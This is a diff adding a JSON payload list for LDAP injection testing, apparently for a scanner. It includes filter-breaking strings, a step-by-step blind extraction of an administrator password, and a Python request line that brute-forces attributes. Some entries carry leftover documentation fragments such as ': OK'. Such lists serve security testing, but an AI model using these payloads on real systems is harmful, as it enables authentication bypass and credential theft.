@@ -1,0 +1,157 @@
+[
+ {
+  "payload": "admin)(&(1=1",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "*)(objectClass=*",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "*)(uid=*",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "*",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "user  = *)(uid=*))(|(uid=*",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "query = (&(uid=*)(uid=*))(|(uid=*)(userPassword={MD5}X03MO1qnZdYdgyfeuILPmQ==))",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "user  = admin)(!(&(1=0",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "query = (&(uid=admin)(!(&(1=0)(userPassword=q))))",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=*))    : OK",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=A*))   : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=B*))   : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=M*))   : OK",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MA*))  : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MB*))  : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MY*))  : OK",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MYA*)) : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MYB*)) : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MYC*)) : KO",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MYK*)) : OK",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(&(sn=administrator)(password=MYKE)) : OK",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "r = requests.post(url, data = {'login':'*)('+str(i)+'=*))\\x00', 'password':'bla'}) #Like (&(login=*)(ITER_VAL=*))\\x00)(password=bla))",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
